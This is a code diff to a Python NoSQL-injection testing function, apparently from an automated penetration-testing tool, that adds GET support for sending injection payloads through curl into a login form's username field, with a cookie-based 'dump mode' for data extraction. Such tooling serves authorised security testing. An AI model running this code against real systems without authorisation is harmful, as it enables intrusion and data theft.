@@ -727,15 +727,22 @@ def nosqli_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     username_field = _username_field(fields)
     cookie = _cookie(ctx, host)
     dump_mode = cookie is not None
+    method = (intent.payload.get("method") or "POST").upper()
     payloads = _NOSQL_DUMP_PAYLOADS if dump_mode else _NOSQL_PAYLOADS
     confirmed: dict | None = None
     result = None
     for payload in payloads:
-        body = urlencode([(k, payload if k == username_field else "x") for k, _ in fields])
         headers_file = out / "nosqli.headers"
         body_file = out / "nosqli.body"
-        argv = ["-sS", "-k", "--max-time", "20", "-X", "POST", "-d", body,
-                "-D", str(headers_file), "-o", str(body_file), "-w", "%{http_code}", url]
+        if method == "GET":
+            query = urlencode([(k, payload if k == username_field else "x") for k, _ in fields])
+            sep = "&" if "?" in url else "?"
+            argv = ["-sS", "-k", "--max-time", "20", "-D", str(headers_file), "-o", str(body_file),
+                    "-w", "%{http_code}", f"{url}{sep}{query}"]
+        else:
+            body = urlencode([(k, payload if k == username_field else "x") for k, _ in fields])
+            argv = ["-sS", "-k", "--max-time", "20", "-X", "POST", "-d", body,
+                    "-D", str(headers_file), "-o", str(body_file), "-w", "%{http_code}", url]
         if cookie:
             argv += ["-H", f"Cookie: {cookie}"]
         cmd = Command(label="nosqli_test", tool="curl",
